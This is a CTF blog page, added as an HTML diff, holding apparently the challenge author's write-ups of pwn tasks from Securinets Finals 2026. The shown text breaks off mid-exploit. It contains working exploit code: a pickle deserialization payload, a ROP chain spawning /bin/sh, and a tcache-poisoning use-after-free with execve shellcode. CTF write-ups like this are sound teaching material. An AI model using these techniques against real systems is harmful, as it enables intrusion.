@@ -1,0 +1,687 @@
+<!DOCTYPE html>
+<html lang="en"><head>
+    <meta charset="utf-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <link rel="shortcut icon" href="/assets/images/luffy.jpg" sizes="any">
+    <link rel="icon" href="/assets/images/luffy.jpg" type="image/svg+xml">
+    <link rel="stylesheet" href="/assets/styles/global.css">
+    <title>Securinets Finals 2026 | PWN writeups | Buddurid's blog</title>
+
+    <!-- SEO Metadata -->
+    <meta property="og:title" content="Securinets Finals 2026 | PWN writeups | Buddurid's blog" />
+    <meta property="og:site_name" content="Buddurid's blog" />
+    <meta property="description" content="writeups for 1 misc + 4 PWN tasks i authored for Securinets Finals 26 ." />
+    <meta property="og:description" content="writeups for 1 misc + 4 PWN tasks i authored for Securinets Finals 26 ." />
+    <meta property="og:type" content="website">
+    <meta property="og:image" content="http://localhost:4000/assets/images/luffy.jpg">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="theme-color" content="#FFBD3F" />
+    <link rel="canonical" href="http://localhost:4000/2026/12/22/Securinets-Finals-2026" />
+
+    <!-- KaTeX -->
+    <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.12.0/dist/katex.min.css" integrity="sha384-AfEj0r4/OFrOo5t7NnNe46zW/tFgW6x/bCJG8FqQCEo3+Aro6EYUG4+cU+KJWu/X" crossorigin="anonymous">
+
+</head>
+<body><div class="load" id="load">
+    <pre class="term" id="term">buddurid@CTF:~$ </pre>
+    <script src="/assets/splashscreen.js"></script>
+</div><nav class="open">
+    <div class="hex" role="img" aria-label="Navigation bar background graphic, styled like the address panel of a hex editor.">
+        <ol><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/><li/></ol>
+    </div>
+    <ul>
+        <li id="splash-hack-zero-for-reference" aria-hidden="true">0</li><li >
+                <a href="/"
+                   title="Me">Me</a>
+            </li><li style="z-index: 1;">
+                <a href="/blog"
+                   title="Blog"highlighted>Blog</a>
+            </li><li >
+                <a href="/ctfs"
+                   title="CTFs">CTFs</a>
+            </li><li >
+                <a href="/ndays"
+                   title="Ndays">Ndays</a>
+            </li></ul>
+
+</nav>
+
+<div class="nav-toggle hamburger-container">
+    <div class="hamburger-button"></div>
+</div>
+
+
+<script>
+    const responsiveNavThreshold = 500;
+    const navOpener = document.querySelector('.nav-toggle');
+    const nav = document.querySelector('nav');
+
+    const toggle = (cl, attr) => cl.contains(attr) ? cl.remove(attr) : cl.add(attr);
+
+    navOpener.addEventListener('click', () => {
+        toggle(nav.classList, 'open');
+    });
+
+    let enabled = false;
+
+    const setResponsive = () => {
+        if (window.innerWidth < responsiveNavThreshold) {
+            if (enabled) return;
+            enabled = true;
+            nav.classList.remove('open');
+            navOpener.classList.add('enabled');
+        }
+        else {
+            if (!enabled) return;
+            enabled = false;
+            nav.classList.add('open');
+            navOpener.classList.remove('enabled');
+        }
+    };
+    setResponsive();
+    window.addEventListener('resize', setResponsive);
+</script>
+<div class="content">
+            <main>
+                <article>
+    <h1 class="post-title">Securinets Finals 2026 | PWN writeups</h1>
+    <p class="post-author-date"><b></b><em> - December 22, 2026</em></p>
+
+
+    <div class="tags">
+
+        <strong>Categories: </strong>
+
+        
+        <span>ctypes</span>
+        
+        <span>ASAN</span>
+        
+        <span>ret2VDSO</span>
+        
+        <span>Java-Unsafe</span>
+        
+        <span>Kernel</span>
+        
+        <span>Userfaultfd</span>
+        
+        <span>Seq_operations</span>
+        
+
+    </div>
+
+    <p><i>writeups for 1 misc + 4 PWN tasks i authored for Securinets Finals 26 .</i></p>
+
+    <hr>
+
+    <p>the usual reminder for my yearly reminder</p>
+
+<p>This is my yearly reminder atp , that i’m looking for a VR , Pentest Or Appsec internship for Q1/Q2 2027 (remote or with relocation) . If you can refer or recommend me for such a position , DM me on discord for further details. you can find my resume at <a href="/resume.pdf">link</a>
+<img src="/assets/posts/house/please.jpg" alt="please" width="100" height="100" /></p>
+
+<p>Securinets Quals 2026 was quite a bang , finishing with <strong>96</strong> weight . For the finals , most of the qualified teams managed to make it to Tunisia . And i was tasked to write some PWN tasks (again), i wrote 4 of them .I also had to take into consideration the CTF was 8 hours , so the difficulty and solve time of the challs should be fair to the players . Thats why i had to think of small tricks , without making overly-complex or multi-chain ideas .</p>
+
+<p>Also big shoutout to our sponsor <strong><a href="https://www.skred.app/">SKRED</a></strong> that helped us deliver such a finals !</p>
+
+<p>Enough yapping and lets get to the juice .</p>
+
+<h1 id="pyson-misc">pySON (misc)</h1>
+
+<h3 id="source">source</h3>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="kn">import</span> <span class="nn">threading</span>
+<span class="kn">import</span> <span class="nn">ctypes</span><span class="p">,</span> <span class="n">pwd</span>
+<span class="kn">import</span> <span class="nn">os</span>
+<span class="kn">import</span> <span class="nn">pickle</span>
+<span class="kn">import</span> <span class="nn">base64</span>
+
+<span class="n">os</span><span class="p">.</span><span class="n">setgroups</span><span class="p">([])</span>
+
+<span class="n">os</span><span class="p">.</span><span class="n">setgid</span><span class="p">(</span><span class="n">pwd</span><span class="p">.</span><span class="n">getpwnam</span><span class="p">(</span><span class="s">"nobody"</span><span class="p">).</span><span class="n">pw_gid</span><span class="p">)</span>
+
+<span class="k">def</span> <span class="nf">JAIL</span><span class="p">():</span>
+    <span class="k">global</span> <span class="n">INPUT</span>
+    <span class="n">libc</span> <span class="o">=</span> <span class="n">ctypes</span><span class="p">.</span><span class="n">CDLL</span><span class="p">(</span><span class="bp">None</span><span class="p">)</span>
+    <span class="n">syscall</span> <span class="o">=</span> <span class="n">libc</span><span class="p">.</span><span class="n">syscall</span>
+    <span class="n">nobody_uid</span> <span class="o">=</span> <span class="n">pwd</span><span class="p">.</span><span class="n">getpwnam</span><span class="p">(</span><span class="s">"nobody"</span><span class="p">).</span><span class="n">pw_uid</span>
+    <span class="n">SYS_setresuid</span> <span class="o">=</span> <span class="mi">117</span>
+    <span class="n">syscall</span><span class="p">(</span><span class="n">SYS_setresuid</span><span class="p">,</span> <span class="n">nobody_uid</span><span class="p">,</span> <span class="n">nobody_uid</span><span class="p">,</span> <span class="n">nobody_uid</span><span class="p">)</span>
+    <span class="k">try</span> <span class="p">:</span>
+        <span class="n">payload</span><span class="o">=</span><span class="n">base64</span><span class="p">.</span><span class="n">b64decode</span><span class="p">(</span><span class="nb">input</span><span class="p">(</span><span class="s">"juice it  :  "</span><span class="p">).</span><span class="n">encode</span><span class="p">())</span>
+        <span class="n">pickle</span><span class="p">.</span><span class="n">loads</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+    <span class="k">except</span> <span class="p">:</span>
+        <span class="nb">exit</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+
+
+<span class="n">t</span> <span class="o">=</span> <span class="n">threading</span><span class="p">.</span><span class="n">Thread</span><span class="p">(</span><span class="n">target</span><span class="o">=</span><span class="n">JAIL</span><span class="p">)</span>
+<span class="n">t</span><span class="p">.</span><span class="n">start</span><span class="p">()</span>
+<span class="n">t</span><span class="p">.</span><span class="n">join</span><span class="p">()</span>
+
+<span class="k">if</span> <span class="mi">1</span><span class="o">==</span><span class="mi">2</span><span class="p">:</span>
+    <span class="k">print</span><span class="p">(</span><span class="s">"nooice !!"</span><span class="p">)</span>
+    <span class="k">print</span><span class="p">(</span><span class="nb">open</span><span class="p">(</span><span class="s">"flag.txt"</span><span class="p">,</span><span class="s">"r"</span><span class="p">).</span><span class="n">read</span><span class="p">())</span>
+</code></pre></div></div>
+
+<h3 id="code-review-">Code review :</h3>
+
+<ol>
+  <li>code creates a new thread , in the new thread , changes change our UID , EUID and SUID to that of the nobody user .</li>
+  <li>the thread deserializes our data , this a typical deserialization of untrusted data that leads to code execution .</li>
+  <li>after waiting for the thread to end , the main thread does an impossible ( theoretically at least xd ) check , and if it is right , it prints the flag for us .
+    <div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">if</span> <span class="mi">1</span><span class="o">==</span><span class="mi">2</span><span class="p">:</span>
+ <span class="k">print</span><span class="p">(</span><span class="s">"ggs"</span><span class="p">)</span>
+ <span class="k">print</span><span class="p">(</span><span class="nb">open</span><span class="p">(</span><span class="s">"flag.txt"</span><span class="p">,</span><span class="s">"r"</span><span class="p">).</span><span class="n">read</span><span class="p">())</span>
+</code></pre></div>    </div>
+    <h3 id="analysis">analysis</h3>
+  </li>
+</ol>
+
+<p>during the thread execution , this is our id</p>
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="nb">id
+</span><span class="nv">uid</span><span class="o">=</span>65534<span class="o">(</span>nobody<span class="o">)</span> <span class="nv">gid</span><span class="o">=</span>65534<span class="o">(</span>nogroup<span class="o">)</span> <span class="nb">groups</span><span class="o">=</span>65534<span class="o">(</span>nogroup<span class="o">)</span>
+</code></pre></div></div>
+<p>so even if we open a shell we can’t read the flags because of our underpriviliged user</p>
+
+<p>which means , instead of trying to look for a way to privescalate from our <strong>nobody</strong> user , it might be easier to actually try to fullfill this condition <code class="language-plaintext highlighter-rouge">1==2</code> xd</p>
+
+<p>The trick to the challenge is to mess with python’s memory , as the memory of the main thread is shared with our thread , and is also accessible to read/write . We can achieve this with the ctypes library .</p>
+
+<h3 id="python-internals">python internals</h3>
+
+<p>One of the things about python is that everything is an object , even number , even small numbers like  1 , 2 … . 
+we can get the address of the object using the <code class="language-plaintext highlighter-rouge">id(obj)</code> function</p>
+
+<p><img src="/assets/posts/finals26/Pasted%20image%2020251218201957.png" alt="img" /></p>
+
+<p>one observation one can make is this 
+<img src="/assets/posts/finals26/Pasted%20image%2020251218202136.png" alt="img" /></p>
+
+<p>we can see that an int object with value 1 for example always points to same memory region , which is not the case for 257 for example . 
+Well with some googling we can find out that this is an optimization python does , as numbers &lt;257 are used more often so it preallocates these objects and always uses them instead of creating/freeing objects . read this <a href="https://docs.python.org/3/c-api/long.html#c.PyLong_FromLong">link1</a> and <a href="https://arpitbhayani.me/blogs/python-caches-integers/">link2</a> for extra explanations</p>
+
+<p>So this means , if we have access to memory , we can corrupt the object of <strong>int 1</strong> for example and change its value to 2 !!
+lets first try that in gdb and then try that with our deserialization primitive</p>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="o">&gt;&gt;&gt;</span> <span class="nb">id</span><span class="o">(</span>0x73<span class="o">)</span>
+10758416
+...
+gef&gt; x/10gx 10758416
+0xa42910 &lt;_PyRuntime+17680&gt;:    0x00000000ffffffff      0x0000000000a05ec0
+0xa42920 &lt;_PyRuntime+17696&gt;:    0x0000000000000008      0x0000000000000073
+0xa42930 &lt;_PyRuntime+17712&gt;:    0x00000000ffffffff      0x0000000000a05ec0
+0xa42940 &lt;_PyRuntime+17728&gt;:    0x0000000000000008      0x0000000000000074
+0xa42950 &lt;_PyRuntime+17744&gt;:    0x00000000ffffffff      0x0000000000a05ec0
+<span class="c">### we can see the object real value being at offset 0x18</span>
+
+
+gef&gt; <span class="nb">set</span> <span class="k">*</span><span class="o">(</span>long<span class="k">*</span><span class="o">)</span><span class="nv">0xa42928</span><span class="o">=</span>0x99 <span class="c"># 153</span>
+
+<span class="o">&gt;&gt;&gt;</span> 0x73
+153
+<span class="o">&gt;&gt;&gt;</span> <span class="nv">0x73</span><span class="o">==</span>0x99
+True
+</code></pre></div></div>
+
+<p>with this we can own this comapraison</p>
+
+<h3 id="exploitation">exploitation</h3>
+<p>first we need to trigger arbitrary python code execution from deserialization using the <code class="language-plaintext highlighter-rouge">__reduce__</code> method .
+one payload we can find online is this</p>
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="k">class</span> <span class="nc">exp</span><span class="p">(</span><span class="nb">object</span><span class="p">):</span>
+	<span class="k">def</span> <span class="nf">__reduce__</span><span class="p">(</span><span class="bp">self</span><span class="p">):</span>
+		<span class="kn">import</span> <span class="nn">os</span>
+		<span class="k">return</span> <span class="p">(</span><span class="n">os</span><span class="p">.</span><span class="n">system</span><span class="p">,</span> <span class="p">(</span><span class="s">"echo pwned"</span><span class="p">,))</span>
+</code></pre></div></div>
+
+<p>with deserialization , we trigger the <code class="language-plaintext highlighter-rouge">breakpoint</code> function which opens an interactive python debug shell .
+So we can execute any python we want easily .
+We can use ctypes library for low level memory access . this a code we can use</p>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">INTP</span> <span class="o">=</span> <span class="n">ctypes</span><span class="p">.</span><span class="n">POINTER</span><span class="p">(</span><span class="n">ctypes</span><span class="p">.</span><span class="n">c_int</span><span class="p">)</span>
+<span class="n">ptr</span> <span class="o">=</span> <span class="n">ctypes</span><span class="p">.</span><span class="n">cast</span><span class="p">(</span><span class="nb">id</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span><span class="o">+</span><span class="mi">24</span><span class="p">,</span> <span class="n">INTP</span><span class="p">)</span>  <span class="c1">### creates an actual pointer 
+</span><span class="n">ptr</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="o">=</span><span class="mi">2</span>  <span class="c1"># changes the content of the pointer to 2 
+</span></code></pre></div></div>
+
+<h1 id="bonjour">Bonjour</h1>
+
+<h3 id="code">code</h3>
+<div class="language-c highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="c1">// clang -fsanitize=address -fsanitize-address-use-after-return=never -g -fno-omit-frame-pointer main.c -no-pie -o main</span>
+<span class="kt">int</span> <span class="nf">main</span><span class="p">(){</span>
+
+    <span class="n">setup</span><span class="p">();</span>
+    <span class="kt">char</span> <span class="n">inp</span><span class="p">[</span><span class="mh">0x30</span><span class="p">];</span>
+    <span class="n">gets</span><span class="p">(</span><span class="n">inp</span><span class="p">);</span>
+    <span class="k">return</span> <span class="mi">1</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></div></div>
+<h3 id="explanation">explanation</h3>
+
+<ul>
+  <li>code was compiled with <strong>ASAN</strong> , which adds a lot of checks and aborts when failing those checks . But we disable checks on return pointer  with <code class="language-plaintext highlighter-rouge">-fsanitize-address-use-after-return=never</code> to make the challenge solvable quickly , if not for this flag ,  our input would be allocated on some allocated memory rather than the stack , which makes the challenge a whole different one.</li>
+  <li>compiling with ASAN provides our binary with every gadget we need , thus making exploitation easier and sufficient without any particular memory leak .</li>
+  <li>the only thing that changes in our case from a normally compiled binary is the stack frame size =&gt; means our offset to RBP changes . FOR this case , stack frame is of size <code class="language-plaintext highlighter-rouge">0xC0</code> instead of it being <code class="language-plaintext highlighter-rouge">0x30</code></li>
+</ul>
+
+<div class="language-bash highlighter-rouge"><div class="highlight"><pre class="highlight"><code>gef&gt; disas main
+Dump of assembler code <span class="k">for function </span>main:
+   0x00000000004f2870 &lt;+0&gt;:     push   rbp
+   0x00000000004f2871 &lt;+1&gt;:     mov    rbp,rsp
+   0x00000000004f2874 &lt;+4&gt;:     and    rsp,0xffffffffffffffe0
+   0x00000000004f2878 &lt;+8&gt;:     sub    rsp,0xc0
+</code></pre></div></div>
+
+<ul>
+  <li>so this challenge actually just comes to finding out the right buffer offset , then it’s just a normal execve(“/bin/sh”) syscall ropchain , you just have to write /bin/sh  in bss before that .</li>
+</ul>
+
+<h3 id="exploit">exploit</h3>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">payload</span><span class="o">=</span><span class="sa">b</span><span class="s">"a"</span><span class="o">*</span><span class="mh">0x98</span>
+
+<span class="n">gets</span><span class="o">=</span><span class="mh">0x000000000041c130</span>
+<span class="n">rdi</span><span class="o">=</span><span class="mh">0x000000000041db8c</span>
+<span class="n">rdx</span><span class="o">=</span><span class="mh">0x0000000000464c02</span>
+<span class="n">rsi</span><span class="o">=</span><span class="mh">0x000000000041d7e0</span>
+<span class="n">writable</span><span class="o">=</span><span class="mh">0x0000000000528000</span><span class="o">+</span><span class="mh">0xc00</span>
+<span class="n">syscall</span><span class="o">=</span><span class="mh">0x0000000000468649</span>
+
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">rdi</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">writable</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">gets</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">rdi</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">writable</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">rsi</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">rdx</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="mi">0</span><span class="p">)</span>
+<span class="n">payload</span><span class="o">+=</span><span class="n">p64</span><span class="p">(</span><span class="n">syscall</span><span class="p">)</span>
+<span class="n">p</span><span class="p">.</span><span class="n">sendline</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span>
+<span class="n">sleep</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+<span class="n">p</span><span class="p">.</span><span class="n">sendline</span><span class="p">(</span><span class="s">"/bin/sh</span><span class="se">\x00</span><span class="s">"</span><span class="p">)</span>
+</code></pre></div></div>
+
+<hr />
+
+<h1 id="java-oriented-programming">Java Oriented Programming</h1>
+
+<h3 id="source-code-review">Source code review</h3>
+
+<p>Movie manager with these functionnalities :</p>
+<ul>
+  <li>allocate a Movie (string) with choosen size and save it to a chosen index in the moviePtrs</li>
+  <li>edit the name of the movie</li>
+  <li>view the contents of the string (memory is not initialized after allocation or reallocation)</li>
+  <li>reallocate the Movie (string) to another allocation with chosen size
+    <h3 id="analysis-1">Analysis</h3>
+  </li>
+</ul>
+
+<p>The program doesnt Allocate using the JVM allocator , it uses the Unsafe package which is used internally by the JVM (at least that’s how it is supposed to be xd) .</p>
+
+<p>looking at its <a href="https://github.com/openjdk/jdk21/blob/master/src/java.base/share/classes/jdk/internal/misc/Unsafe.java">source code</a></p>
+
+<div class="language-java highlighter-rouge"><div class="highlight"><pre class="highlight"><code>
+<span class="kd">public</span> <span class="kt">long</span> <span class="nf">allocateMemory</span><span class="o">(</span><span class="kt">long</span> <span class="n">bytes</span><span class="o">)</span> <span class="o">{</span>
+	<span class="n">bytes</span> <span class="o">=</span> <span class="n">alignToHeapWordSize</span><span class="o">(</span><span class="n">bytes</span><span class="o">);</span>
+	<span class="n">allocateMemoryChecks</span><span class="o">(</span><span class="n">bytes</span><span class="o">);</span>
+	<span class="k">if</span> <span class="o">(</span><span class="n">bytes</span> <span class="o">==</span> <span class="mi">0</span><span class="o">)</span> <span class="o">{</span>
+		<span class="k">return</span> <span class="mi">0</span><span class="o">;</span>
+	<span class="o">}</span>
+	<span class="kt">long</span> <span class="n">p</span> <span class="o">=</span> <span class="n">allocateMemory0</span><span class="o">(</span><span class="n">bytes</span><span class="o">);</span>
+	<span class="k">if</span> <span class="o">(</span><span class="n">p</span> <span class="o">==</span> <span class="mi">0</span><span class="o">)</span> <span class="o">{</span>
+		<span class="k">throw</span> <span class="k">new</span> <span class="nf">OutOfMemoryError</span><span class="o">(</span><span class="s">"Unable to allocate "</span> <span class="o">+</span> <span class="n">bytes</span> <span class="o">+</span> <span class="s">" bytes"</span><span class="o">);</span>
+	<span class="o">}</span>
+	<span class="k">return</span> <span class="n">p</span><span class="o">;</span>
+
+<span class="o">}</span>
+
+</code></pre></div></div>
+
+<p><code class="language-plaintext highlighter-rouge">allocateMemory0</code> is a native function used by JVM and is implemented in cpp , looking at its <a href="https://github.com/openjdk/jdk21/blob/890adb6410dab4606a4f26a942aed02fb2f55387/src/hotspot/share/prims/unsafe.cpp#L348">code</a></p>
+<div class="language-cpp highlighter-rouge"><div class="highlight"><pre class="highlight"><code>
+<span class="n">UNSAFE_ENTRY</span><span class="p">(</span><span class="n">jlong</span><span class="p">,</span> <span class="n">Unsafe_AllocateMemory0</span><span class="p">(</span><span class="n">JNIEnv</span> <span class="o">*</span><span class="n">env</span><span class="p">,</span> <span class="n">jobject</span> <span class="n">unsafe</span><span class="p">,</span> <span class="n">jlong</span> <span class="n">size</span><span class="p">))</span> <span class="p">{</span>
+	<span class="kt">size_t</span> <span class="n">sz</span> <span class="o">=</span> <span class="p">(</span><span class="kt">size_t</span><span class="p">)</span><span class="n">size</span><span class="p">;</span>
+	<span class="n">assert</span><span class="p">(</span><span class="n">is_aligned</span><span class="p">(</span><span class="n">sz</span><span class="p">,</span> <span class="n">HeapWordSize</span><span class="p">),</span> <span class="s">"sz not aligned"</span><span class="p">);</span>
+	<span class="kt">void</span><span class="o">*</span> <span class="n">x</span> <span class="o">=</span> <span class="n">os</span><span class="o">::</span><span class="n">malloc</span><span class="p">(</span><span class="n">sz</span><span class="p">,</span> <span class="n">mtOther</span><span class="p">);</span>
+	<span class="k">return</span> <span class="n">addr_to_java</span><span class="p">(</span><span class="n">x</span><span class="p">);</span>
+
+<span class="p">}</span> <span class="n">UNSAFE_END</span>
+
+</code></pre></div></div>
+
+<p>we can see that <code class="language-plaintext highlighter-rouge">Unsafe_AllocateMemory0</code> allocates memory using the supported system allocator , in our case the <code class="language-plaintext highlighter-rouge">libc malloc</code> allocator .
+same goes for <code class="language-plaintext highlighter-rouge">free</code> and <code class="language-plaintext highlighter-rouge">realloc</code> .</p>
+
+<p>This unsafe functionnality is used internally by the JVM to use memory that is not tracked by the <code class="language-plaintext highlighter-rouge">GC</code> and to have more low-level power in case of optimisations …</p>
+
+<p>Well this comes with some risks xd</p>
+
+<h3 id="bugs-">bugs :</h3>
+
+<ul>
+  <li>
+    <p>usage of uninitialized memory after allocation or reallocation , which results in leaking some pointers which is helpful in our case</p>
+  </li>
+  <li>
+    <p>the reallocation functionnality is not handled correctly , as it has an edge case . Reading the <a href="https://linux.die.net/man/3/realloc">manpage</a> , we can see that passing <code class="language-plaintext highlighter-rouge">new size == 0</code> will free the allocation that we wanted to resize . In this case <code class="language-plaintext highlighter-rouge">U.reallocateMemory</code> returns 0 then throws an Excpetion , which doesnt revert any of the changes made »&gt; a dangling pointer of a freed chnuk is left in our collection for use . We now have a Use-After-Free</p>
+  </li>
+</ul>
+
+<h3 id="exploitation-">exploitation :</h3>
+
+<ul>
+  <li>get heap leak from uninitialized chunk memory</li>
+  <li>use resize(0) to get a dangling freed pointer</li>
+  <li>use edit on that free chunk for a simple <code class="language-plaintext highlighter-rouge">tcache poisoning</code> attack</li>
+  <li>use the arbitrary allocation to get an allocation into an <code class="language-plaintext highlighter-rouge">rwx</code> memory region , used by the JVM itself . Interestingly enough ,the rwx region could be calculated from the heap leak .</li>
+  <li>write our own shellcode then at some the jwm will execute it , make sure to pad our shellcode to increase our chances of landing on a correct instruction</li>
+</ul>
+
+<div class="language-python highlighter-rouge"><div class="highlight"><pre class="highlight"><code><span class="n">add_movie</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>
+<span class="n">add_movie</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>
+
+<span class="n">resize_movie</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mi">0</span><span class="p">)</span>
+<span class="n">resize_movie</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="mi">0</span><span class="p">)</span>
+
+<span class="n">leak</span><span class="o">=</span><span class="n">view_movie</span><span class="p">(</span><span class="mi">0</span><span class="p">)[:</span><span class="mi">5</span><span class="p">]</span>
+<span class="n">leak</span><span class="o">=</span><span class="n">u64</span><span class="p">(</span><span class="n">leak</span><span class="p">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span><span class="n">p8</span><span class="p">(</span><span class="mi">0</span><span class="p">)))</span>
+
+<span class="n">ptr0</span><span class="o">=</span><span class="n">leak</span>  <span class="c1">### this is ptr0&gt;&gt;12
+</span><span class="n">log</span><span class="p">.</span><span class="n">critical</span><span class="p">(</span><span class="nb">hex</span><span class="p">(</span><span class="n">ptr0</span><span class="p">))</span>
+
+<span class="c1">### now we reallocate again but free them in reverse order 
+</span>
+<span class="n">add_movie</span><span class="p">(</span><span class="mi">3</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>  <span class="c1">## this is 1 previously
+</span><span class="n">add_movie</span><span class="p">(</span><span class="mi">4</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>  <span class="c1">## this is 0 previously
+</span>
+<span class="n">resize_movie</span><span class="p">(</span><span class="mi">3</span><span class="p">,</span><span class="mi">0</span><span class="p">)</span>
+<span class="n">resize_movie</span><span class="p">(</span><span class="mi">4</span><span class="p">,</span><span class="mi">0</span><span class="p">)</span>
+
+
+<span class="n">leak2</span><span class="o">=</span><span class="n">view_movie</span><span class="p">(</span><span class="mi">4</span><span class="p">)[:</span><span class="mi">6</span><span class="p">]</span>
+<span class="n">leak2</span><span class="o">=</span><span class="n">u64</span><span class="p">(</span><span class="n">leak2</span><span class="p">.</span><span class="n">ljust</span><span class="p">(</span><span class="mi">8</span><span class="p">,</span><span class="n">p8</span><span class="p">(</span><span class="mi">0</span><span class="p">)))</span> <span class="c1">### this leak 2 = (ptr0&gt;&gt;12)^ptr1
+</span><span class="n">leak2</span><span class="o">=</span><span class="p">(</span><span class="n">leak2</span><span class="o">^</span><span class="n">ptr0</span><span class="p">)</span> 
+<span class="n">log</span><span class="p">.</span><span class="n">critical</span><span class="p">(</span><span class="nb">hex</span><span class="p">(</span><span class="n">leak2</span><span class="p">))</span>
+
+<span class="c1">### now we have the exact address of chunk 1, we can defeat safe-linking easily 
+### we restore the free list to the way it was "chunk 1 &gt; chunk 2 &gt; null"
+</span>
+<span class="n">add_movie</span><span class="p">(</span><span class="mi">5</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>  <span class="c1">## this is 0 previously
+</span><span class="n">add_movie</span><span class="p">(</span><span class="mi">6</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>  <span class="c1">## this is 1 previously
+</span>
+<span class="n">resize_movie</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="mi">0</span><span class="p">)</span>
+<span class="n">resize_movie</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="mi">0</span><span class="p">)</span>
+
+
+<span class="n">page</span><span class="o">=</span> <span class="n">leak2</span><span class="o">&amp;</span><span class="p">(</span><span class="o">~</span><span class="mh">0xffffff</span><span class="p">)</span>
+<span class="n">rwx</span><span class="o">=</span><span class="n">page</span><span class="o">-</span><span class="mh">0x102c9000</span>
+<span class="n">target</span><span class="o">=</span><span class="n">rwx</span><span class="o">+</span><span class="mh">0xc4a0</span> <span class="o">-</span><span class="mh">0x300</span>
+<span class="n">log</span><span class="p">.</span><span class="n">critical</span><span class="p">(</span><span class="s">"target : "</span><span class="o">+</span><span class="nb">hex</span><span class="p">(</span><span class="n">target</span><span class="p">))</span>
+
+<span class="n">edit_movie</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="n">p64</span><span class="p">(</span><span class="n">target</span><span class="o">^</span><span class="p">(</span><span class="n">leak2</span><span class="o">&gt;&gt;</span><span class="mi">12</span><span class="p">)))</span>
+<span class="n">add_movie</span><span class="p">(</span><span class="mi">11</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>
+<span class="n">add_movie</span><span class="p">(</span><span class="mi">12</span><span class="p">,</span><span class="mh">0x3c0</span><span class="p">)</span>   <span class="c1">### this should hold our allocation
+#debug()
+</span>
+<span class="n">shell</span><span class="o">=</span><span class="s">'''
+    lea rdi,[rip+shell]
+    mov rsi,0
+    mov rdx,0
+    mov rax,0x3b
+    syscall
+    shell:
+    .string "/bin/sh"
+
+'''</span>
+
+<span class="n">shellcode</span><span class="o">=</span><span class="n">asm</span><span class="p">(</span><span class="n">shell</span><span class="p">)</span>  <span class="c1">### execve("/bin/sh",NULL,NULL) shellcode
